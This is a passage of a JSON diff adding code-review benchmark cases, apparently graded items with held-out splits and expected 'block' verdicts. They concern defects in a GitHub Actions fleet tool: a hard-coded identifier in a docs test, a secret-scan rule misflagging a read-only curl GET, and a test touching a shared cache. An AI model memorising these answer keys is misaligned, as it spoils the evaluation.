+          "critical": false,
+          "files": [
+            "agent_write_token_default_branch_5879_docs_test.ts"
+          ],
+          "terms": [
+            [
+              "GHA-PERM-004",
+              "hard-code*",
+              "hardcode*",
+              "literal",
+              "identifier"
+            ],
+            [
+              "scanner",
+              "live module",
+              "import*",
+              "drift",
+              "source"
+            ]
+          ],
+          "statement": "The documentation-drift suite hard-codes GHA-PERM-004 and never reads repo_settings_scanner.ts, which emits that identifier, so the docs assertions pass against stale prose if the scanner's identifier changes; the drift rule says every value is imported from the live module."
+        }
+      ],
+      "source": {
+        "pr": 5938,
+        "issue": 5879,
+        "base": "9603ebdac949ab3075f18d3728dfa8ba9e69f082",
+        "head": "96398dc27b839e954668cdb01522a022efa131e8",
+        "paths": [
+          "worker/deno/tests/agent_write_token_default_branch_5879_docs_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 96398dc27 (PR #5938) reported the defect; the author fixed it in c980e42a2 by importing the id from repo_settings_scanner.ts.",
+        "Label rests on reading the test and the documentation-drift rule that every value is imported from the live module."
+      ],
+      "inputSha256": "8d253b867b8211b6553e455f3f0d206444b26e5a9b0f68a7467139434d298a4b"
+    },
+    {
+      "id": "case-40",
+      "split": "held-out",
+      "category": "regression",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "public-key-get",
+          "critical": false,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "public-key",
+              "public key",
+              "GET",
+              "read-only",
+              "read only"
+            ],
+            [
+              "write*",
+              "method"
+            ]
+          ],
+          "statement": "restSecretWriteOn treats any URL under a secrets endpoint as a scope write without checking the method, so curl -X GET …/actions/secrets/public-key, which the base allowed, is now a blocking 'Secret written' finding."
+        }
+      ],
+      "source": {
+        "pr": 5936,
+        "issue": 5863,
+        "base": "8eaa704edb840f1d6058e50bb2b17542eec18d1e",
+        "head": "6586db3f29a8c75f670f0e1a35557990f7e20c5b",
+        "paths": [
+          "worker/deno/lib/fleet_review_secret_scan.ts",
+          "worker/deno/tests/fleet_review_secret_scan_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 6586db3f2 (PR #5936) reported the defect; the author fixed it in b0624cd1e.",
+        "Re-run for this corpus: the tests at b0624cd1e run against this head's source give 96 passed, 2 failed, failing \"a direct REST read of the secrets endpoint is silent, and a real write beside it still fires\" and one other; they all pass at b0624cd1e."
+      ],
+      "inputSha256": "f2037bc338b5b0f4441568607f94f95229f3065ef75ef1a98645e931bc3afb9b"
+    },
+    {
+      "id": "case-41",
+      "split": "development",
+      "category": "test-standards",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "host-label-cache",
+          "critical": false,
+          "files": [
+            "babysitter_split_out_finish_5896_test.ts"
+          ],
+          "terms": [
+            [
+              "label cache",
+              "label-cache",
+              "vibe-label-cache",
+              "cacheDir",
+              "cache dir*",
+              "defaultLabelCacheDir",
+              "sharedTmpStateDir"
+            ],
+            [
+              "host",
+              "shared",
+              "tmp*",
+              "TMPDIR",
+              "outside",
+              "default"
+            ]
+          ],
+          "statement": "The test runs the production default fileSplitOutIssues with no cacheDir, so ensureLabelExists uses defaultLabelCacheDir(), the host's shared ${TMPDIR}/vibe-label-cache-<user>, reading and invalidating the live worker's cache for a real fleet repo."
+        }
+      ],
+      "source": {
+        "pr": 5901,
+        "issue": 5896,
+        "base": "6c062053b76ae251f719956288c4864c7c12a7ea",
+        "head": "430b8cb6f7c6a7ea02ed67a012ee321d557e5c0e",
+        "paths": [
+          "worker/deno/tests/babysitter_split_out_finish_5896_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 430b8cb6f (PR #5901) reported the defect; the author fixed it in 070fb0682.",
+        "Re-run for this corpus: running the test at this head with a fresh, empty TMPDIR leaves a vibe-label-cache-uid0 directory behind, outside any directory the test made."
+      ],
+      "inputSha256": "73e09b164fc99c8d52b887fc568679bb0339b0c0022370dc6c42739bfa057130"
     }
   ],
   "excluded": [
